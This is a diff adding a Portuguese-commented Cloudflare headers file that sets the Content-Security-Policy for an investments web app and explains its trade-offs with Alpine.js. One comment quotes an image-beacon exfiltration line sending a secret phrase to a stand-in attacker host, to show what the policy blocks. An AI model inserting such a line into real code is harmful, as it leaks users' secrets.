@@ -1,0 +1,29 @@
+# 7a.CK.3 — cabecalhos de seguranca das respostas de ASSET do Worker
+# investimentos-app (Workers Static Assets le este arquivo, nao o serve).
+#
+# NAO vale para resposta gerada pelo Worker (/comite/*, /olho, /reserva,
+# /conferencia, que estao no `assets.run_worker_first` do wrangler.jsonc):
+# essas levam os mesmos cabecalhos por `comCabecalhosDeSeguranca` em
+# worker/index.js. Duas camadas, uma regra; tests/worker/csp.test.mjs trava a
+# identidade lendo ESTE arquivo.
+#
+# O que a politica compra, e o que nao compra -- sem retorica:
+#
+# - `'unsafe-eval'` em script-src fica porque o Alpine AVALIA expressao de
+#   atributo (`x-text`, `@click`, `:style`); sem ele o app nao roda.
+# - `'unsafe-inline'` em style-src fica porque o Alpine aplica `:style` de
+#   valor STRING por `setAttribute("style", ...)`, que o style-src governa.
+#   (A §5.3 da spec diz "ha atributo de estilo no HTML"; medido em 29/11/2026,
+#   o index.html nao tem um `style=` literal -- sao 33 `:style=` do Alpine. A
+#   conclusao e a mesma, o mecanismo e este.)
+#
+# LOGO: isto NAO impede XSS de executar. O que ele faz e fechar a SAIDA --
+# `connect-src 'self'` barra fetch para dominio de terceiro e
+# `img-src 'self' data:` barra o truque do `new Image().src = "https://mau/?" +
+# frase`. Para um segredo cujo unico valor para o atacante esta em sair do
+# aparelho, a saida e o controle que importa. `frame-ancestors` e
+# `form-action 'none'` fecham clickjacking e POST para fora.
+/*
+  Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-eval'; style-src 'self' 'unsafe-inline'; img-src 'self' data:; connect-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'none'
+  X-Content-Type-Options: nosniff
+  Referrer-Policy: no-referrer
